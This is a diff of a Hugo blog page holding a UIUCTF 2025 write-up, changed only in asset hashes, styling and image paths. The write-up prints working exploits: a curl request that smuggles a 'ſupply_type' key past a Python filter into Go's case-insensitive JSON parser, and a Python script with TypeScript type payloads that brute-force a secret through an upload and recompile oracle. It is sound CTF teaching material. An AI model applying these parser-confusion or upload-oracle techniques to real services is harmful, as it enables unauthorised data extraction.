@@ -31,7 +31,7 @@
 
 
 
-<script defer language="javascript" type="text/javascript" src="/js/bundle.min.5991d603939a6d188be342b278a4555db90f163903158c623d2c39fde3d82cb3.js"></script>
+<script defer language="javascript" type="text/javascript" src="/js/bundle.min.d451ff92e80abc2a828eb9bb262e4db374bd4e954642f9245c54eec84bf690f3.js"></script>
 
 
 
@@ -118,13 +118,13 @@
 
 
 
-<meta name="generator" content="Hugo 0.147.3">
+<meta name="generator" content="Hugo 0.172.1">
 
 
     
     
 
-<link type="text/css" rel="stylesheet" href="/css/bundle.min.b5eaddd9a28696cdc8c031f4520174a4bdea465f9e0b47bb0ec6846a5bd100fc.css">
+<link type="text/css" rel="stylesheet" href="/css/bundle.min.cb07e71d6df1e9ac23937466ae0d1f2c24a179fffc3c35bd5f71c845e1968ac7.css">
 
 
     
@@ -491,7 +491,7 @@ powered by <a target="_blank" href="https://gohugo.io">Hugo</a> | themed with <a
 <p>Let&rsquo;s start by diving into the handout that is provided!</p>
 <p>Within the archive, we have a Dockerfile, nsjail.cfg, a few html files, index.py, sample_shipments.py, go.mod and main.go of which index.py and main.go are most important.</p>
 <p>Given below is a quick overview of both the files along with a few debugging statements that&rsquo;s not there in the original files which I added for understanding the flow of data between the two programs.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-py" data-lang="py"><span style="display:flex;"><span><span style="color:#f92672">from</span> flask <span style="color:#f92672">import</span> Flask, render_template, request, redirect, url_for
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-py" data-lang="py"><span style="display:flex;"><span><span style="color:#f92672">from</span> flask <span style="color:#f92672">import</span> Flask, render_template, request, redirect, url_for
 </span></span><span style="display:flex;"><span><span style="color:#f92672">from</span> data.sample_shipments <span style="color:#f92672">import</span> SAMPLE_SHIPMENTS
 </span></span><span style="display:flex;"><span><span style="color:#f92672">import</span> uuid
 </span></span><span style="display:flex;"><span><span style="color:#f92672">import</span> os
@@ -530,7 +530,7 @@ powered by <a target="_blank" href="https://gohugo.io">Hugo</a> | themed with <a
 <li><code>/new_shipment</code> - serves new_shipment.html</li>
 <li><code>/create_shipment</code> - POST route which accepts multipart-formdata, formats it into json, and and passes it into <code>processing_service</code> which is our compiled go binary.</li>
 </ul>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-go" data-lang="go"><span style="display:flex;"><span><span style="color:#f92672">package</span> <span style="color:#a6e22e">main</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-go" data-lang="go"><span style="display:flex;"><span><span style="color:#f92672">package</span> <span style="color:#a6e22e">main</span>
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span><span style="color:#f92672">import</span> (
 </span></span><span style="display:flex;"><span>	<span style="color:#e6db74">&#34;encoding/json&#34;</span>
@@ -583,30 +583,33 @@ powered by <a target="_blank" href="https://gohugo.io">Hugo</a> | themed with <a
 <li><code>sendShipment</code> - A very simple function which returns flag is the <code>shipment.SupplyType == &quot;flag&quot;</code>.</li>
 </ul>
 <p>To get the flag we simply have to send a payload which python server process into json <code>{&quot;supply_type&quot;:&quot;flag&quot;}</code> and sends to the go binary. Alas, its not so simple - the following part of the python code checks whether <code>supply_type</code> is in the json keys of the data it converted from formdata to json and if so, will return 400 bad request.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-py" data-lang="py"><span style="display:flex;"><span><span style="color:#66d9ef">if</span> shipment_data[<span style="color:#e6db74">&#39;supply_type&#39;</span>] <span style="color:#f92672">==</span> <span style="color:#e6db74">&#34;flag&#34;</span>:
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-py" data-lang="py"><span style="display:flex;"><span><span style="color:#66d9ef">if</span> shipment_data[<span style="color:#e6db74">&#39;supply_type&#39;</span>] <span style="color:#f92672">==</span> <span style="color:#e6db74">&#34;flag&#34;</span>:
 </span></span><span style="display:flex;"><span>        <span style="color:#66d9ef">return</span> <span style="color:#e6db74">&#34;Error: Invalid supply type&#34;</span>, <span style="color:#ae81ff">400</span>
-</span></span></code></pre></div><p><img src="image.png" alt="bad request"></p>
+</span></span></code></pre></div><p><img src="/posts/uiuctf-2025/image.png" alt="bad request"></p>
 <p>The first path I explored relied on the fact that <code>encoding/json</code> unmarshal function <a href="https://pkg.go.dev/encoding/json#Unmarshal" target="_blank">accepts case-insensitive matches</a>.</p>
 <blockquote>
-<p>To unmarshal JSON into a struct, Unmarshal matches incoming object keys to the keys used by Marshal (either the struct field name or its tag), preferring an exact match but also accepting a case-insensitive match.</p></blockquote>
+<p>To unmarshal JSON into a struct, Unmarshal matches incoming object keys to the keys used by Marshal (either the struct field name or its tag), preferring an exact match but also accepting a case-insensitive match.</p>
+</blockquote>
 <p>But this ends up being irrelevant because of the following line in the python code.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-py" data-lang="py"><span style="display:flex;"><span>shipment_data <span style="color:#f92672">=</span> {k<span style="color:#f92672">.</span>lower(): v <span style="color:#66d9ef">for</span> k, v <span style="color:#f92672">in</span> request<span style="color:#f92672">.</span>form<span style="color:#f92672">.</span>items()}
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-py" data-lang="py"><span style="display:flex;"><span>shipment_data <span style="color:#f92672">=</span> {k<span style="color:#f92672">.</span>lower(): v <span style="color:#66d9ef">for</span> k, v <span style="color:#f92672">in</span> request<span style="color:#f92672">.</span>form<span style="color:#f92672">.</span>items()}
 </span></span></code></pre></div><p>Whatever key value pair we send, the keys are taken, converted into lower case and then put into json. Basically, <code>SuPpLy_TyPe=flag</code> would become <code>{&quot;supply_type&quot;:&quot;flag&quot;}</code>.</p>
 <p>The next path was based around json interoperability. Initially, the idea of duplicate keys floated around in my head but based on <a href="https://bishopfox.com/blog/json-interoperability-vulnerabilities" target="_blank">this</a> blog, both python json library and encoding/json in go has last key preference. Moreover, even if we send duplicate formdata values, request.form.items() will only take the first value corresponding to the key.</p>
 <h3 id="exploitation">Exploitation</h3>
 <p><a href="https://blog.trailofbits.com/2025/06/17/unexpected-security-footguns-in-gos-parsers/" target="_blank">This</a> blog contains a detailed look into go&rsquo;s parsers, json, xml and yaml but in our case(pun intended), case insensitive key matching in go turned out to be the key to solving the challenge.</p>
 <blockquote>
 <p>You can even use Unicode characters! In the example below, we’re using ſ (the unicode character named Latin small letter long s) as an s, and K (the unicode character for the Kelvin sign) as a k. From our testing of the <a href="https://cs.opensource.google/go/go/&#43;/master:src/encoding/json/fold.go" target="_blank">JSON library code</a> that does the comparison, only these two unicode characters match ASCII characters.
-<a href="https://blog.trailofbits.com/2025/06/17/unexpected-security-footguns-in-gos-parsers/#case-insensitive-key-matching" target="_blank">https://blog.trailofbits.com/2025/06/17/unexpected-security-footguns-in-gos-parsers/#case-insensitive-key-matching</a></p></blockquote>
+<a href="https://blog.trailofbits.com/2025/06/17/unexpected-security-footguns-in-gos-parsers/#case-insensitive-key-matching" target="_blank">https://blog.trailofbits.com/2025/06/17/unexpected-security-footguns-in-gos-parsers/#case-insensitive-key-matching</a></p>
+</blockquote>
 <p>The unicode character <code>ſ</code> which will be <code>s</code> in go will not trigger the python check for &ldquo;supply_type&rdquo; and lead to us getting the flag. We just have to include another normal &ldquo;supply_type&rdquo; in the formdata with any value other than flag so that python does not throw an error &ldquo;supply_type&rdquo; not found.</p>
 <h3 id="final-exploit">Final Exploit</h3>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>curl -X POST http://localhost:8000/create_shipment <span style="color:#ae81ff">\
-</span></span></span><span style="display:flex;"><span><span style="color:#ae81ff"></span>  -d <span style="color:#e6db74">&#39;supply_type=notflag&#39;</span> <span style="color:#ae81ff">\
-</span></span></span><span style="display:flex;"><span><span style="color:#ae81ff"></span>  -d <span style="color:#e6db74">&#39;ſupply_type=flag&#39;</span>
-</span></span></code></pre></div><p><img src="image-1.png" alt="got flag">
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>curl -X POST http://localhost:8000/create_shipment <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  -d <span style="color:#e6db74">&#39;supply_type=notflag&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  -d <span style="color:#e6db74">&#39;ſupply_type=flag&#39;</span>
+</span></span></code></pre></div><p><img src="/posts/uiuctf-2025/image-1.png" alt="got flag">
 Run the curl with remote url and we get the flag.</p>
 <blockquote>
-<p>Flag = uiuctf{maybe_we_should_check_schemas_8e229f}</p></blockquote>
+<p>Flag = uiuctf{maybe_we_should_check_schemas_8e229f}</p>
+</blockquote>
 <h2 id="upload-upload-and-away">Upload, Upload, and Away!</h2>
 <p><strong>Challenge points</strong>: 189
 <strong>No. of solves</strong>: 36</p>
@@ -624,7 +627,7 @@ Run the curl with remote url and we get the flag.</p>
 <li>The infra runs with read-only rootfs plus allowlist of writable paths via tmpfs, so you have permission issues locally but remotely it is not.</li>
 </ul>
 <p>Assuming the handout was extracted to <code>/tmp/challenge</code>, these command should run the handout locally in docker and it will be similar to what is happening on the remote infra (though remotely we don&rsquo;t run the extra <code>npx tsc</code> step during <code>docker run</code>):</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>$ mv index_provided.ts index.ts; docker build .
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>$ mv index_provided.ts index.ts; docker build .
 </span></span><span style="display:flex;"><span><span style="color:#f92672">[</span>...<span style="color:#f92672">]</span>
 </span></span><span style="display:flex;"><span><span style="color:#f92672">=</span>&gt; <span style="color:#f92672">=</span>&gt; writing image sha256:1f7929ab75b7f3e8afcc6f806bf825dedf62bbf94040d835e534eeefe71d6ad9
 </span></span><span style="display:flex;"><span>$ docker run --rm --read-only --tmpfs /app/images --tmpfs /app/dist:mode<span style="color:#f92672">=</span><span style="color:#ae81ff">1777</span> sha256:1f7929ab75b7f3e8afcc6f806bf825dedf62bbf94040d835e534eeefe71d6ad9 sh -c <span style="color:#e6db74">&#39;npx tsc; npm start&#39;</span>
@@ -641,10 +644,10 @@ Run the curl with remote url and we get the flag.</p>
 <li>Try out every payload chatgpt tells me to, send output from console log back, repeat</li>
 <li>Somehow land on a payload which throws error during compilation and shows flag which sparks an idea:</li>
 </ol>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-ts" data-lang="ts"><span style="display:flex;"><span><span style="color:#66d9ef">import</span> { <span style="color:#a6e22e">flag</span> } <span style="color:#66d9ef">from</span> <span style="color:#e6db74">&#34;../index&#34;</span>;
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-ts" data-lang="ts"><span style="display:flex;"><span><span style="color:#66d9ef">import</span> { <span style="color:#a6e22e">flag</span> } <span style="color:#66d9ef">from</span> <span style="color:#e6db74">&#34;../index&#34;</span>;
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span><span style="color:#75715e">// Cause a type error that includes the flag in the message
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span><span style="color:#66d9ef">const</span> <span style="color:#a6e22e">x</span>: <span style="color:#66d9ef">never</span> <span style="color:#f92672">=</span> <span style="color:#a6e22e">flag</span>;
+</span></span></span><span style="display:flex;"><span><span style="color:#66d9ef">const</span> <span style="color:#a6e22e">x</span>: <span style="color:#66d9ef">never</span> <span style="color:#f92672">=</span> <span style="color:#a6e22e">flag</span>;
 </span></span></code></pre></div><ol start="7">
 <li>Remember <code>filecount</code> from reading code in step 4</li>
 <li>Prompt - &ldquo;Since the only leak/sink we have is the filecount thingy, is there any way to check the flag character by character and if true increment the filecount and if not, don&rsquo;t increment the filecount?&rdquo; - it fails</li>
@@ -654,7 +657,7 @@ Run the curl with remote url and we get the flag.</p>
 <li>Somehow Get chatgpt to write script and automate this - Success!!!</li>
 </ol>
 <h3 id="final-exploit-1">Final Exploit</h3>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-py" data-lang="py"><span style="display:flex;"><span><span style="color:#f92672">import</span> requests
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-py" data-lang="py"><span style="display:flex;"><span><span style="color:#f92672">import</span> requests
 </span></span><span style="display:flex;"><span><span style="color:#f92672">import</span> string
 </span></span><span style="display:flex;"><span><span style="color:#f92672">import</span> time
 </span></span><span style="display:flex;"><span>
@@ -719,10 +722,11 @@ Run the curl with remote url and we get the flag.</p>
 </span></span><span style="display:flex;"><span>        <span style="color:#66d9ef">if</span> try_char(c):
 </span></span><span style="display:flex;"><span>            <span style="color:#66d9ef">break</span>
 </span></span></code></pre></div><blockquote>
-<p>Flag = uiuctf{turing_complete_azolwkamgj}</p></blockquote>
+<p>Flag = uiuctf{turing_complete_azolwkamgj}</p>
+</blockquote>
 <h3 id="analysis-1">Analysis</h3>
 <p>To understand how the exploit works, we have to first take a look at how the challenge is running. Within package.json we can see the following:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-json" data-lang="json"><span style="display:flex;"><span><span style="color:#e6db74">&#34;scripts&#34;</span><span style="color:#960050;background-color:#1e0010">:</span> {
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-json" data-lang="json"><span style="display:flex;"><span><span style="color:#e6db74">&#34;scripts&#34;</span><span style="color:#960050;background-color:#1e0010">:</span> {
 </span></span><span style="display:flex;"><span>  <span style="color:#f92672">&#34;start&#34;</span>: <span style="color:#e6db74">&#34;concurrently \&#34;tsc -w\&#34; \&#34;nodemon dist/index.js\&#34;&#34;</span>
 </span></span><span style="display:flex;"><span>}
 </span></span></code></pre></div><p>2 processes are ran at the same time - tsc and nodemon.</p>
@@ -731,7 +735,7 @@ Run the curl with remote url and we get the flag.</p>
 <li>nodemon dist/index.js: nodemon is a node.js utility that watches for changes in the file and then restarts server when change is detected.</li>
 </ul>
 <p>Within index.ts, we have a route which allows us to upload files and this file upload can be used to trigged a change.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-ts" data-lang="ts"><span style="display:flex;"><span>...
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-ts" data-lang="ts"><span style="display:flex;"><span>...
 </span></span><span style="display:flex;"><span><span style="color:#66d9ef">const</span> <span style="color:#a6e22e">imagesDir</span> <span style="color:#f92672">=</span> <span style="color:#a6e22e">path</span>.<span style="color:#a6e22e">join</span>(<span style="color:#a6e22e">__dirname</span>, <span style="color:#e6db74">&#34;../images&#34;</span>);
 </span></span><span style="display:flex;"><span><span style="color:#66d9ef">if</span> (<span style="color:#f92672">!</span><span style="color:#a6e22e">fs</span>.<span style="color:#a6e22e">existsSync</span>(<span style="color:#a6e22e">imagesDir</span>)) {
 </span></span><span style="display:flex;"><span>  <span style="color:#a6e22e">fs</span>.<span style="color:#a6e22e">mkdirSync</span>(<span style="color:#a6e22e">imagesDir</span>, { <span style="color:#a6e22e">recursive</span>: <span style="color:#66d9ef">true</span> });
@@ -764,29 +768,29 @@ Run the curl with remote url and we get the flag.</p>
 <p><code>/upload</code> also takes the <code>path.basename</code> of whatever file name we give so we cannot upload file with name like <code>../index.ts</code> to upload into parent directory.</p>
 <p>Now we come to the core part of the challenge and we&rsquo;ll start backwards from the exploit.
 Ok, so why does it work?</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>curl --path-as-is -i -s -k -X <span style="color:#e6db74">$&#39;POST&#39;</span> <span style="color:#ae81ff">\
-</span></span></span><span style="display:flex;"><span><span style="color:#ae81ff"></span>    -H <span style="color:#e6db74">$&#39;Host: localhost:3000&#39;</span> -H <span style="color:#e6db74">$&#39;Content-Length: 371&#39;</span> -H <span style="color:#e6db74">$&#39;sec-ch-ua-platform: \&#34;macOS\&#34;&#39;</span> -H <span style="color:#e6db74">$&#39;Accept-Language: en-US,en;q=0.9&#39;</span> -H <span style="color:#e6db74">$&#39;sec-ch-ua: \&#34;Not)A;Brand\&#34;;v=\&#34;8\&#34;, \&#34;Chromium\&#34;;v=\&#34;138\&#34;&#39;</span> -H <span style="color:#e6db74">$&#39;Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryWANkqPdrdWpkY6Xl&#39;</span> -H <span style="color:#e6db74">$&#39;sec-ch-ua-mobile: ?0&#39;</span> -H <span style="color:#e6db74">$&#39;User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/138.0.0.0 Safari/537.36&#39;</span> -H <span style="color:#e6db74">$&#39;Accept: */*&#39;</span> -H <span style="color:#e6db74">$&#39;Origin: http://localhost:3000&#39;</span> -H <span style="color:#e6db74">$&#39;Sec-Fetch-Site: same-origin&#39;</span> -H <span style="color:#e6db74">$&#39;Sec-Fetch-Mode: cors&#39;</span> -H <span style="color:#e6db74">$&#39;Sec-Fetch-Dest: empty&#39;</span> -H <span style="color:#e6db74">$&#39;Referer: http://localhost:3000/&#39;</span> -H <span style="color:#e6db74">$&#39;Accept-Encoding: gzip, deflate, br&#39;</span> -H <span style="color:#e6db74">$&#39;Connection: keep-alive&#39;</span> <span style="color:#ae81ff">\
-</span></span></span><span style="display:flex;"><span><span style="color:#ae81ff"></span>    --data-binary <span style="color:#e6db74">$&#39;------WebKitFormBoundaryWANkqPdrdWpkY6Xl\x0d\x0aContent-Disposition: form-data; name=\&#34;file\&#34;; filename=\&#34;index.ts\&#34;\x0d\x0aContent-Type: text/javascript\x0d\x0a\x0d\x0aimport { flag } from \&#34;../index\&#34;;\x0d\x0a\x0d\x0a// Only compiles if the flag starts with correct guess\x0d\x0atype Check = typeof flag extends `ui${string}` ? true : never;\x0d\x0aconst test: Check = true;\x0d\x0a\x0a\x0d\x0a------WebKitFormBoundaryWANkqPdrdWpkY6Xl--\x0d\x0a&#39;</span> <span style="color:#ae81ff">\
-</span></span></span><span style="display:flex;"><span><span style="color:#ae81ff"></span>    <span style="color:#e6db74">$&#39;http://localhost:3000/upload&#39;</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>curl --path-as-is -i -s -k -X <span style="color:#e6db74">$&#39;POST&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>    -H <span style="color:#e6db74">$&#39;Host: localhost:3000&#39;</span> -H <span style="color:#e6db74">$&#39;Content-Length: 371&#39;</span> -H <span style="color:#e6db74">$&#39;sec-ch-ua-platform: \&#34;macOS\&#34;&#39;</span> -H <span style="color:#e6db74">$&#39;Accept-Language: en-US,en;q=0.9&#39;</span> -H <span style="color:#e6db74">$&#39;sec-ch-ua: \&#34;Not)A;Brand\&#34;;v=\&#34;8\&#34;, \&#34;Chromium\&#34;;v=\&#34;138\&#34;&#39;</span> -H <span style="color:#e6db74">$&#39;Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryWANkqPdrdWpkY6Xl&#39;</span> -H <span style="color:#e6db74">$&#39;sec-ch-ua-mobile: ?0&#39;</span> -H <span style="color:#e6db74">$&#39;User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/138.0.0.0 Safari/537.36&#39;</span> -H <span style="color:#e6db74">$&#39;Accept: */*&#39;</span> -H <span style="color:#e6db74">$&#39;Origin: http://localhost:3000&#39;</span> -H <span style="color:#e6db74">$&#39;Sec-Fetch-Site: same-origin&#39;</span> -H <span style="color:#e6db74">$&#39;Sec-Fetch-Mode: cors&#39;</span> -H <span style="color:#e6db74">$&#39;Sec-Fetch-Dest: empty&#39;</span> -H <span style="color:#e6db74">$&#39;Referer: http://localhost:3000/&#39;</span> -H <span style="color:#e6db74">$&#39;Accept-Encoding: gzip, deflate, br&#39;</span> -H <span style="color:#e6db74">$&#39;Connection: keep-alive&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>    --data-binary <span style="color:#e6db74">$&#39;------WebKitFormBoundaryWANkqPdrdWpkY6Xl\x0d\x0aContent-Disposition: form-data; name=\&#34;file\&#34;; filename=\&#34;index.ts\&#34;\x0d\x0aContent-Type: text/javascript\x0d\x0a\x0d\x0aimport { flag } from \&#34;../index\&#34;;\x0d\x0a\x0d\x0a// Only compiles if the flag starts with correct guess\x0d\x0atype Check = typeof flag extends `ui${string}` ? true : never;\x0d\x0aconst test: Check = true;\x0d\x0a\x0a\x0d\x0a------WebKitFormBoundaryWANkqPdrdWpkY6Xl--\x0d\x0a&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>    <span style="color:#e6db74">$&#39;http://localhost:3000/upload&#39;</span>
 </span></span></code></pre></div><p>This is what started the entire chain of thought.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-ts" data-lang="ts"><span style="display:flex;"><span><span style="color:#66d9ef">const</span> <span style="color:#a6e22e">x</span>: <span style="color:#66d9ef">never</span> <span style="color:#f92672">=</span> <span style="color:#a6e22e">flag</span>;
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-ts" data-lang="ts"><span style="display:flex;"><span><span style="color:#66d9ef">const</span> <span style="color:#a6e22e">x</span>: <span style="color:#66d9ef">never</span> <span style="color:#f92672">=</span> <span style="color:#a6e22e">flag</span>;
 </span></span></code></pre></div><p>This is a type assignment that will cause a compile-time error because the flag is of type <code>string</code> and not <code>never</code>.
-<img src="image-2.png" alt="flag in error">
+<img src="/posts/uiuctf-2025/image-2.png" alt="flag in error">
 When we upload this to the server, this is the error we get. Ok but how do we extract the flag?</p>
 <p>This is where the <code>filecount</code> variable comes into play. Basically, after we uploaded the above file which caused an error if we check filecount, we can see that it is 1. But then if we upload another file which does not cause an error, something like the following, we can observe that the filecount goes back to 0.
-<img src="image-5.png" alt="upload no error">
-<img src="image-4.png" alt="filecount 0">
+<img src="/posts/uiuctf-2025/image-5.png" alt="upload no error">
+<img src="/posts/uiuctf-2025/image-4.png" alt="filecount 0">
 This happens because nodemon restarts index.js since a change is detected and this resets the <code>flagcount</code> variable to 0.</p>
 <p>Now that we have an oracle, all that&rsquo;s left to do is bruteforce the flag character by character to help with that, we can make use of <a href="https://www.typescriptlang.org/docs/handbook/2/template-literal-types.html" target="_blank">Template Literal Types</a> in typescript.
 The following payload I found on <a href="https://discord.com/channels/722150434566963293/1398866105149296771/1399343614689280062" target="_blank">discord</a> is easier to understand.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-ts" data-lang="ts"><span style="display:flex;"><span><span style="color:#66d9ef">import</span> { <span style="color:#a6e22e">flag</span> } <span style="color:#66d9ef">from</span> <span style="color:#e6db74">&#34;./index.ts&#34;</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-ts" data-lang="ts"><span style="display:flex;"><span><span style="color:#66d9ef">import</span> { <span style="color:#a6e22e">flag</span> } <span style="color:#66d9ef">from</span> <span style="color:#e6db74">&#34;./index.ts&#34;</span>
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span><span style="color:#66d9ef">type</span> <span style="color:#a6e22e">lol</span> <span style="color:#f92672">=</span> <span style="color:#e6db74">`uiuctf{&lt;guess&gt;</span><span style="color:#e6db74">${</span><span style="color:#66d9ef">string</span><span style="color:#e6db74">}</span><span style="color:#e6db74">}`</span>;
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span><span style="color:#66d9ef">const</span> <span style="color:#a6e22e">lel</span>: <span style="color:#66d9ef">lol</span> <span style="color:#f92672">=</span> <span style="color:#a6e22e">flag</span>;
 </span></span></code></pre></div><p>This type enforces that any value of type <code>lol</code> must begin with <code>uiuctf{&lt;guess&gt;</code> followed by any string. So we can replace <code>&lt;guess&gt;</code> character by character and upload the file and after each upload, check if <code>filecount</code> is 0. If its 0 then the character is correct.</p>
 <p>In the exploit that chatgpt generated, a variation of the payload is being used along with and extra step of utilizing the delete files endpoint to reset filecount to 0 after each upload and check.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-ts" data-lang="ts"><span style="display:flex;"><span><span style="color:#66d9ef">import</span> { <span style="color:#a6e22e">flag</span> } <span style="color:#66d9ef">from</span> <span style="color:#e6db74">&#34;../index&#34;</span>;
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-ts" data-lang="ts"><span style="display:flex;"><span><span style="color:#66d9ef">import</span> { <span style="color:#a6e22e">flag</span> } <span style="color:#66d9ef">from</span> <span style="color:#e6db74">&#34;../index&#34;</span>;
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span><span style="color:#66d9ef">type</span> <span style="color:#a6e22e">Check</span> <span style="color:#f92672">=</span> <span style="color:#66d9ef">typeof</span> <span style="color:#a6e22e">flag</span> <span style="color:#66d9ef">extends</span> <span style="color:#e6db74">`{guess}</span><span style="color:#e6db74">${</span><span style="color:#66d9ef">string</span><span style="color:#e6db74">}</span><span style="color:#e6db74">`</span> <span style="color:#f92672">?</span> <span style="color:#66d9ef">true</span> <span style="color:#f92672">:</span> <span style="color:#66d9ef">never</span>;
 </span></span><span style="display:flex;"><span><span style="color:#66d9ef">const</span> <span style="color:#a6e22e">test</span>: <span style="color:#66d9ef">Check</span> <span style="color:#f92672">=</span> <span style="color:#66d9ef">true</span>;
